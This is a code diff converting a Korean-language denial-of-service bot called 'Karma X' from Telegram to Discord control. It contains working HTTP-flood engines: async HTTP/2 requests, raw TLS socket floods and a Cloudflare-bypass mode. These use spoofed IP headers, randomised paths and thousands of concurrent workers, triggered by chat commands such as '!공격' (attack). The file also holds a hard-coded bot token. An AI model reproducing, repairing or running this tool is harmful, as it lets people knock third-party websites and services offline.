@@ -1,5 +1,5 @@
-# karma_x_bot.py
-# pip install pyTelegramBotAPI httpx[http2] aiohttp cloudscraper pysocks
+# karma_x_discord.py
+# pip install discord.py httpx[http2] aiohttp cloudscraper pysocks
 
 import os
 import time
@@ -12,15 +12,16 @@ from datetime import datetime, timedelta
 from urllib.parse import urlparse
 from concurrent.futures import ThreadPoolExecutor
 
-import telebot
+import discord
+from discord.ext import commands
 import httpx
 import aiohttp
 from aiohttp import ClientSession, TCPConnector
 import cloudscraper
 
 # ==================== CONFIG ====================
-BOT_TOKEN = "MTU3NTg0MjkxNjE2Nzk4MzIzNw.GYjXnJ.YS15piYvBJuBGpg2E3GxUpkNUHr2Xvf-yFM62Q"
-ADMIN_IDS = [1350789101179109408]
+TOKEN = "MTU3NTg0MjkxNjE2Nzk4MzIzNw.GYjXnJ.YS15piYvBJuBGpg2E3GxUpkNUHr2Xvf-yFM62Q"
+ADMIN_IDS = [1350789101179109408]          # 네 디스코드 ID
 
 MAX_POWER = 30
 MAX_DURATION = 1800
@@ -29,8 +30,11 @@ DEFAULT_POWER = 8
 PROXY_FILE = "proxy.txt"
 UA_FILE = "ua.txt"
 
-# ==================== GLOBAL ====================
-bot = telebot.TeleBot(BOT_TOKEN)
+# ==================== BOT SETUP ====================
+intents = discord.Intents.default()
+intents.message_content = True
+bot = commands.Bot(command_prefix="!", intents=intents)
+
 running = {}
 ua_list = []
 proxy_list = []
@@ -44,7 +48,6 @@ def load_resources():
         ua_list = [
             "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
             "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
-            "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
         ]
     if os.path.exists(PROXY_FILE):
         with open(PROXY_FILE, "r", encoding="utf-8", errors="ignore") as f:
@@ -52,17 +55,17 @@ def load_resources():
 
 load_resources()
 
-def is_admin(uid: int) -> bool:
-    return uid in ADMIN_IDS
+def is_admin(user_id: int) -> bool:
+    return user_id in ADMIN_IDS
 
-def rand_ua() -> str:
+def rand_ua():
     return random.choice(ua_list)
 
-def rand_path() -> str:
-    junk = ''.join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=random.randint(4, 11)))
-    return random.choice(["/", f"/{junk}", f"/?v={random.randint(1000,99999)}", f"/index?{junk}", f"/{junk}.php"])
+def rand_path():
+    junk = ''.join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=random.randint(4, 10)))
+    return random.choice(["/", f"/{junk}", f"/?v={random.randint(1000,99999)}", f"/index?{junk}"])
 
-def spoof_ip() -> str:
+def spoof_ip():
     return f"{random.randint(11,223)}.{random.randint(0,255)}.{random.randint(0,255)}.{random.randint(1,254)}"
 
 # ==================== ENGINES ====================
@@ -82,30 +85,9 @@ async def engine_async(url: str, duration: int, workers: int, stop_event: thread
                         "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
                         "X-Forwarded-For": spoof_ip(),
                         "X-Real-IP": spoof_ip(),
-                        "Client-IP": spoof_ip(),
                         "Connection": "keep-alive",
                     }
                     await client.get(base + rand_path(), headers=headers)
-                except:
-                    pass
-        await asyncio.gather(*[worker() for _ in range(workers)], return_exceptions=True)
-
-async def engine_aio(url: str, duration: int, workers: int, stop_event: threading.Event):
-    end = time.time() + duration
-    connector = TCPConnector(limit=workers, limit_per_host=workers, force_close=False)
-    timeout = aiohttp.ClientTimeout(total=6)
-
-    async with ClientSession(connector=connector, timeout=timeout) as session:
-        async def worker():
-            while not stop_event.is_set() and time.time() < end:
-                try:
-                    headers = {
-                        "User-Agent": rand_ua(),
-                        "X-Forwarded-For": spoof_ip(),
-                        "Connection": "keep-alive",
-                    }
-                    async with session.get(url + rand_path(), headers=headers, ssl=False) as resp:
-                        await resp.read()
                 except:
                     pass
         await asyncio.gather(*[worker() for _ in range(workers)], return_exceptions=True)
@@ -128,8 +110,7 @@ def engine_socket(url: str, duration: int, threads: int, stop_event: threading.E
                     ctx.check_hostname = False
                     ctx.verify_mode = ssl.CERT_NONE
                     sock = ctx.wrap_socket(sock, server_hostname=host)
-
-                for _ in range(150):
+                for _ in range(120):
                     if stop_event.is_set() or time.time() >= end:
                         break
                     ip = spoof_ip()
@@ -168,52 +149,23 @@ def engine_cf(url: str, duration: int, threads: int, stop_event: threading.Event
         for f in futures:
             f.result()
 
-async def engine_proxy(url: str, duration: int, workers: int, stop_event: threading.Event):
-    if not proxy_list:
-        return
-    end = time.time() + duration
-
-    async def worker(proxy):
-        proxy_url = f"http://{proxy}"
-        async with httpx.AsyncClient(proxies=proxy_url, timeout=6.0, verify=False) as client:
-            while not stop_event.is_set() and time.time() < end:
-                try:
-                    headers = {
-                        "User-Agent": rand_ua(),
-                        "X-Forwarded-For": spoof_ip(),
-                        "Connection": "keep-alive",
-                    }
-                    await client.get(url + rand_path(), headers=headers)
-                except:
-                    pass
-
-    tasks = [asyncio.create_task(worker(random.choice(proxy_list))) for _ in range(workers)]
-    await asyncio.gather(*tasks, return_exceptions=True)
-
 # ==================== CONTROL ====================
-def start_attack(chat_id: int, method: str, url: str, power: int, duration: int):
-    if chat_id in running:
-        return False, "이미 공격 중. /stop 먼저."
+def start_attack(channel, author_id: int, method: str, url: str, power: int, duration: int):
+    if author_id in running:
+        return False, "이미 공격 중임. `!stop` 먼저 해."
 
     stop_event = threading.Event()
     until = datetime.now() + timedelta(seconds=duration)
-    workers = min(2500, power * 130)
+    workers = min(2000, power * 120)
 
     def runner():
         try:
             if method == "async":
                 asyncio.run(engine_async(url, duration, workers, stop_event))
-            elif method == "aio":
-                asyncio.run(engine_aio(url, duration, workers, stop_event))
             elif method == "socket":
-                engine_socket(url, duration, max(80, workers // 2), stop_event)
+                engine_socket(url, duration, max(60, workers // 2), stop_event)
             elif method == "cf":
-                engine_cf(url, duration, max(60, workers // 3), stop_event)
-            elif method == "proxy":
-                if not proxy_list:
-                    bot.send_message(chat_id, "proxy.txt 비어있음")
-                    return
-                asyncio.run(engine_proxy(url, duration, workers, stop_event))
+                engine_cf(url, duration, max(40, workers // 3), stop_event)
             elif method == "full":
                 def t1():
                     asyncio.run(engine_async(url, duration, workers // 2, stop_event))
@@ -226,106 +178,99 @@ def start_attack(chat_id: int, method: str, url: str, power: int, duration: int)
                 th1.join()
                 th2.join()
         finally:
-            if chat_id in running:
-                del running[chat_id]
+            if author_id in running:
+                del running[author_id]
                 try:
-                    bot.send_message(chat_id, f"✅ 종료\n`{method}` → `{url}`", parse_mode="Markdown")
+                    asyncio.run_coroutine_threadsafe(
+                        channel.send(f"✅ 종료됨\n`{method}` → `{url}`"),
+                        bot.loop
+                    )
                 except:
                     pass
 
-    running[chat_id] = {
+    running[author_id] = {
         "stop": stop_event,
         "info": f"{method} | power {power} | {duration}s → {url}",
         "until": until,
     }
     threading.Thread(target=runner, daemon=True).start()
-    return True, f"🚀 시작\n메서드: `{method}`\n파워: `{power}`\n동시성: `\~{workers}`\n시간: `{duration}`초\n타겟: `{url}`"
+    return True, f"🚀 시작\n메서드: `{method}`\n파워: `{power}`\n시간: `{duration}`초\n타겟: `{url}`"
 
-def stop_attack(chat_id: int):
-    if chat_id not in running:
+def stop_attack(author_id: int):
+    if author_id not in running:
         return False, "진행 중인 공격 없음"
-    running[chat_id]["stop"].set()
-    info = running[chat_id]["info"]
-    del running[chat_id]
+    running[author_id]["stop"].set()
+    info = running[author_id]["info"]
+    del running[author_id]
     return True, f"🛑 중지됨\n{info}"
 
 # ==================== COMMANDS ====================
-@bot.message_handler(commands=["start", "help"])
-def cmd_help(m):
-    if not is_admin(m.from_user.id):
-        return bot.reply_to(m, "권한 없음")
+@bot.event
+async def on_ready():
+    print(f"[*] Logged in as {bot.user}")
+
+@bot.command()
+async def 도움말(ctx):
+    if not is_admin(ctx.author.id):
+        return
     text = (
-        "*Karma X Bot*\n\n"
-        "`/attack <method> <url> <seconds> [power]`\n"
-        "`/stop`  `/status`  `/methods`\n\n"
+        "**Karma X Discord Bot**\n\n"
+        "`!공격 <메서드> <URL> <시간> [파워]`\n"
+        "`!중지`\n"
+        "`!상태`\n"
+        "`!메서드`\n\n"
         "예시:\n"
-        "`/attack full https://example.com 120 10`\n"
-        "`/attack async https://example.com 180 12`"
+        "`!공격 full https://example.com 90 8`"
     )
-    bot.reply_to(m, text, parse_mode="Markdown")
+    await ctx.send(text)
 
-@bot.message_handler(commands=["methods"])
-def cmd_methods(m):
-    if not is_admin(m.from_user.id):
+@bot.command()
+async def 메서드(ctx):
+    if not is_admin(ctx.author.id):
         return
     text = (
-        "*메서드*\n"
-        "`full` - async + socket (최강)\n"
+        "**사용 가능 메서드**\n"
+        "`full` - 가장 강함\n"
         "`async` - HTTP/2\n"
-        "`aio` - aiohttp\n"
         "`socket` - 로우 소켓\n"
-        "`cf` - Cloudflare 우회\n"
-        "`proxy` - 프록시\n\n"
-        f"power: 1\~{MAX_POWER}"
+        "`cf` - Cloudflare 우회"
     )
-    bot.reply_to(m, text, parse_mode="Markdown")
+    await ctx.send(text)
 
-@bot.message_handler(commands=["status"])
-def cmd_status(m):
-    if not is_admin(m.from_user.id):
+@bot.command()
+async def 상태(ctx):
+    if not is_admin(ctx.author.id):
         return
-    if m.chat.id in running:
-        info = running[m.chat.id]["info"]
-        left = int((running[m.chat.id]["until"] - datetime.now()).total_seconds())
-        bot.reply_to(m, f"🔥 진행 중\n{info}\n남은 시간: `{left}`초", parse_mode="Markdown")
+    if ctx.author.id in running:
+        info = running[ctx.author.id]["info"]
+        left = int((running[ctx.author.id]["until"] - datetime.now()).total_seconds())
+        await ctx.send(f"🔥 진행 중\n{info}\n남은 시간: `{left}`초")
     else:
-        bot.reply_to(m, "현재 공격 없음")
+        await ctx.send("현재 공격 없음")
 
-@bot.message_handler(commands=["stop"])
-def cmd_stop(m):
-    if not is_admin(m.from_user.id):
+@bot.command()
+async def 중지(ctx):
+    if not is_admin(ctx.author.id):
         return
-    ok, msg = stop_attack(m.chat.id)
-    bot.reply_to(m, msg)
+    ok, msg = stop_attack(ctx.author.id)
+    await ctx.send(msg)
 
-@bot.message_handler(commands=["attack"])
-def cmd_attack(m):
-    if not is_admin(m.from_user.id):
-        return bot.reply_to(m, "권한 없음")
+@bot.command()
+async def 공격(ctx, method: str, url: str, duration: int, power: int = DEFAULT_POWER):
+    if not is_admin(ctx.author.id):
+        return await ctx.send("권한 없음")
 
-    parts = m.text.split()
-    if len(parts) < 4:
-        return bot.reply_to(m, "사용법: `/attack <method> <url> <seconds> [power]`", parse_mode="Markdown")
-
-    method = parts[1].lower()
-    url = parts[2]
-    try:
-        duration = int(parts[3])
-        power = int(parts[4]) if len(parts) > 4 else DEFAULT_POWER
-    except:
-        return bot.reply_to(m, "시간이랑 파워는 숫자로")
-
+    method = method.lower()
     power = max(1, min(MAX_POWER, power))
     duration = max(10, min(MAX_DURATION, duration))
 
     if not url.startswith("http"):
-        return bot.reply_to(m, "URL은 http/https로 시작")
+        return await ctx.send("URL은 http/https로 시작해야 함")
 
-    ok, msg = start_attack(m.chat.id, method, url, power, duration)
-    bot.reply_to(m, msg, parse_mode="Markdown")
+    ok, msg = start_attack(ctx.channel, ctx.author.id, method, url, power, duration)
+    await ctx.send(msg)
 
-# ==================== START ====================
+# ==================== RUN ====================
 if __name__ == "__main__":
-    print("[*] Karma X Bot started")
-    print(f"[*] UA: {len(ua_list)} | Proxy: {len(proxy_list)}")
-    bot.infinity_polling()
+    print("[*] Karma X Discord Bot starting...")
+    bot.run(TOKEN)
